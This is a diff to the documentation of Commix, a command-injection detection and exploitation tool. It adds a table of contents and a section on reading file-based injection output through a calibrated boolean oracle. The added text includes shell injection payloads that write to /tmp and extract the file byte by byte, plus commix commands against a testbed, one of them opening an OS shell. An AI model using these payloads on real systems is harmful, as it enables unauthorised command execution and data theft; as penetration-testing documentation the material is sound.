@@ -1,5 +1,42 @@
 **Commix** is capable of **detecting** and **exploiting** a wide range of **command injection** vulnerabilities across various scenarios. These techniques are broadly categorized based on how command execution results are observed by the attacker.
 
+## Contents
+
+- [Summary of Injection Techniques](#summary-of-injection-techniques)
+- [Two separate choices: what is injected into, and how execution is proven](#two-separate-choices-what-is-injected-into-and-how-execution-is-proven)
+- [Results-Based Injections](#results-based-injections)
+- [Commix supports the following results-based injection techniques](#commix-supports-the-following-results-based-injection-techniques)
+  - [1. Results-Based Classic Command Injection](#1-results-based-classic-command-injection)
+    - [Example Payloads](#example-payloads)
+    - [On Unix-like and on Windows targets](#on-unix-like-and-on-windows-targets)
+  - [2. Dynamic Code Evaluation](#2-dynamic-code-evaluation)
+    - [On Unix-like and on Windows targets](#on-unix-like-and-on-windows-targets-1)
+  - [3. Shellshock (Bash Injection) Module](#3-shellshock-bash-injection-module)
+    - [Example Header Injection](#example-header-injection)
+- [Blind Injections](#blind-injections)
+- [Commix supports the following blind injection techniques](#commix-supports-the-following-blind-injection-techniques)
+  - [1. Boolean-Based Technique (Blind)](#1-boolean-based-technique-blind)
+  - [2. Time-Based Technique (Blind)](#2-time-based-technique-blind)
+    - [Example Payload](#example-payload)
+    - [On Unix-like and on Windows targets](#on-unix-like-and-on-windows-targets-2)
+    - [Against an evaluation sink (`--eval`)](#against-an-evaluation-sink---eval)
+  - [3. Out-of-Band Technique (Blind)](#3-out-of-band-technique-blind)
+    - [Example Payload](#example-payload-1)
+    - [Reaching the server](#reaching-the-server)
+    - [Recovering output](#recovering-output)
+  - [4. File-Based Technique (Blind)](#4-file-based-technique-blind)
+    - [On Unix-like and on Windows targets](#on-unix-like-and-on-windows-targets-3)
+    - [Against an evaluation sink (`--eval`)](#against-an-evaluation-sink---eval-1)
+    - [File-Based via a temporary directory](#file-based-via-a-temporary-directory)
+    - [Checking for a boolean oracle first](#checking-for-a-boolean-oracle-first)
+    - [Example Payload](#example-payload-2)
+    - [Example Scenario](#example-scenario)
+    - [Against an evaluation sink (`--eval`)](#against-an-evaluation-sink---eval-2)
+    - [On Windows targets](#on-windows-targets)
+- [Recovering output from time-related techniques](#recovering-output-from-time-related-techniques)
+- [Windows and Unix-like targets at a glance](#windows-and-unix-like-targets-at-a-glance)
+
+
 ### Summary of Injection Techniques
 
 | Technique      | Type                      | Output Access             | Speed    | Requirements                                  |
@@ -259,13 +296,19 @@ Where the automatic reading is not enough, say what a true answer looks like:
 >   nothing back, a test chained with `|| exit` leaves the shell before the CGI script runs, so the
 >   page the server serves when there is no script is the "no" and the ordinary page is the "yes".
 >   Engaged by itself, and only after the same calibration as anywhere else.
+> - A question that reads as neither true nor false - a lagging response under `--threads`, most
+>   often - is asked once more before that byte is given up on. One still unresolved after the retry
+>   is marked `?` in the output rather than dropped from it, the same way the time-related techniques
+>   already mark theirs.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/POST/blind.php" --data="addr=127.0.0.1" --technique=b
 ```
 
 ```bash
-python commix.py --url="http://commix-testbed/scenarios/regular/GET/blind_exit_status.php?addr=127.0.0.1" --technique=b --string="<b>Host is up" --os-shell
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/blind_exit_status.php?addr=127.0.0.1" \
+  --technique=b --string="<b>Host is up" --os-shell
 ```
 
 #### 2. Time-Based Technique (Blind)
@@ -547,6 +590,65 @@ When the web root (e.g., `/var/www/`) is **not writable**, the attacker can use 
 These directories are usually writable by the web server user (e.g., `www-data`), allowing attackers to store output there.
 
 However, since these files may not be directly accessible via the web interface, the attacker can combine this method with a **time-based readout** to infer the contents.
+
+##### Checking for a boolean oracle first
+
+Because this technique already writes the command's output to a file, it can also read that file the
+cheap way the boolean-based technique does - a byte at a time, calibrated against the target's own
+pages, instead of paying a delay per candidate value. Two payloads are asked once, during
+confirmation: one that reads the file and asks a question that holds, one that asks the same
+question in reverse. Where the target's pages already tell those two apart the way boolean-based
+expects, extraction reads the file through that oracle instead of through delays, and `--threads`
+speeds it up the same way it does for the boolean-based technique.
+
+Where no such oracle can be calibrated - the two pages read the same, or the target answers noisily -
+commix falls back to the delay-based reading described below, exactly as before.
+
+> [!NOTE]
+> - Tried on Windows targets too, read the way the boolean-based technique itself would read one -
+>   through a calibrated PowerShell marker probe rather than a bare exit status, since cmd.exe hands
+>   neither back to the page.
+> - Tried against an evaluation sink (`--eval`) as well, through the same PHP/Python grammar the
+>   language's own boolean-based technique already builds its questions from.
+> - Not tried with `--interpreter` set, the one restriction the boolean-based technique still places
+>   on itself.
+> - `-v1` reports which of the two actually read the file, so the mechanism behind a run's output is
+>   never left for it to imply.
+
+##### Example Payload
+
+Calibration writes a marker of a known length, then asks the shell's own exit status whether the file
+reads back to that length - the same yes/no the boolean-based technique asks, calibrated against a
+question already known to hold and one already known not to:
+
+```bash
+;GHX=$(echo GLQESS >/tmp/PAAOAV.txt);GHX1=$(cat /tmp/PAAOAV.txt);[ 6 -eq ${#GHX1} ];
+```
+
+Once that reads correctly both ways, extraction bisects the same file through the oracle - its
+length, then each byte's ordinal:
+
+```bash
+;GHX=$(cat /tmp/PAAOAV.txt);[ ${#GHX} -ge 6 ];
+;[ 98 -le $(printf '%d' "'$(cut -c1 /tmp/PAAOAV.txt)") ];
+```
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/POST/blind.php" --data="addr=127.0.0.1" --technique=f --hostname -v1
+```
+
+```
+[debug] Trying to calibrate a boolean-based oracle for the created file.
+[debug] The created file is read via a calibrated boolean-based oracle.
+```
+
+Where none can be calibrated, the same run reports the fallback instead, and reads the file the
+delay-based way described below:
+
+```
+[debug] Trying to calibrate a boolean-based oracle for the created file.
+[debug] No oracle could be calibrated; trying time-based extraction.
+```
 
 ##### Example Scenario
 
